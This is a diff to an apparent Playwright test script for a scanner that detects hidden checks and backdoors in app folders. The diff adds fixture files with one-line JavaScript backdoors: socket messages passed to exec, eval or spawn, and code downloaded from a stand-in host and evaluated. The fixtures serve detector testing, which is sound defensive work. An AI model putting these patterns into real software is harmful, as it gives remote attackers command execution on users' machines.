@@ -22,7 +22,16 @@ BAD={ # name: files
  'inside compressed data':{'cache.bin':zlib.compress(('const p="'+base64.b64encode(blocks()).decode()+'";'+OPEN).encode())},
  'opened from two scripts':{'data.db':blocks(),'x.node':ADDON,**dict(FAR)},
 }
+DOOR={
+ 'socket runs commands':{'main.js':"ws.on('message',async(m)=>{log(1);exec(m.toString())})"},
+ 'shortened code':{'main.js':'s.onmessage=e=>{let t=1;eval(e.data)};'+words(300)},
+ 'named shell module':{'main.js':"ws.onmessage=(e)=>{child_process.exec(e.data)}"},
+ 'parsed order':{'main.js':"sock.on('data',function(d){spawn(JSON.parse(d).cmd)})"},
+ 'downloads then runs':{'main.js':"eval(await(await fetch('https://x.io/a')).text())"},
+}
 GOOD={
+ 'text matching on messages':{'main.js':"s.on('data',(a)=>{const c=/^x(.*)/.exec(a.toString());const d=re.exec(a);show(c,d)})"},
+ 'local tool server':{'main.js':"http.createServer(h).listen(0);ws.on('message',m=>show(m));function r(c){return exec(c)}"},
  'plain chat app':{'main.js':words(9000),'icon.png':PNG,'data.json':json.dumps({'a':words(3000)})},
  'compressed data':{'main.js':'zlib.inflate(x)','cache.bin':zlib.compress(words(200000).encode(),9)},
  **{f'compressed data {i}':{'main.js':'x','cache.bin':zlib.compress(words(60000*i).encode(),9)} for i in range(2,8)},
@@ -40,17 +49,17 @@ async def main():
         async def done():
             await pg.wait_for_timeout(200); await pg.wait_for_selector('#busy',state='hidden',timeout=300000); return await pg.evaluate(look)
         fails=0
-        for kind,want in ((BAD,True),(GOOD,False)):
+        for kind,want in ((BAD,True),(DOOR,'door'),(GOOD,False)):
             for name,files in kind.items():
                 d=os.path.join(t,name.replace(' ','-'))
                 for f,c in {'package.json':'{"name":"demo","version":"1.0"}',**files}.items():
                     os.makedirs(os.path.dirname(os.path.join(d,f)),exist_ok=True); open(os.path.join(d,f),'wb').write(c if isinstance(c,bytes) else c.encode())
-                await pg.set_input_files('#dir',d); x=await done(); ok=(x['t']=='Possible hidden check found')==want and (want or not any('broken' in v for v in x['v'])); fails+=not ok
+                await pg.set_input_files('#dir',d); x=await done(); ok=(x['t']=='Possible backdoor found') if want=='door' else (x['t']=='Possible hidden check found')==want and (want or not any('broken' in v for v in x['v'])); fails+=not ok
                 print('ok  ' if ok else 'FAIL',name,'->',x['t'],x['f'])
         print('fingerprints',(await pg.inner_text('#lists'))[-420:].replace('\n',' ')[:200])
         for f in sys.argv[1:]:
             await pg.set_input_files('#file',f); x=await done(); print('REAL',os.path.basename(f),'->',x['t'],x['v'],x['f'])
-            for i in ('locked','misname','blob','mangled','unlock','profile','section','odd'):
+            for i in ('rce','door','staff','reach','weaken','persist','locked','misname','blob','mangled','unlock','profile','section','odd'):
                 e=pg.locator(f'#f-{i} .ev'); n=await e.count()
                 if n: print('   ',i,[(await e.nth(k).text_content())[:230] for k in range(min(n,3))])
         # recordings
